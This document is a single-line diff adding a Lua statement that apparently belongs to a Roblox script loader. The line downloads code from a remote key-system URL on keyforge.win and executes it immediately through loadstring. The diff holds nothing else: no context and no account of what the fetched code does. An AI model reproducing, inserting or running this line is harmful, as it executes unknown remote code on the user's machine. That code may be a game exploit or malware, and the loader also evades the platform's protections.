@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://www.keyforge.win/v1/load/cmt55hc1950xdqwp4v7m8s6i6?e=1&script=cmt560v6b51i2qwp4q6etmtmf&lsig=cG3sD7RamLbYBhlANbLPoSgiz-9FpBYlLSm8INmoOhA".."&_cb="..tostring(os.clock()).."-"..tostring(math.random(1,1e9)),true))()
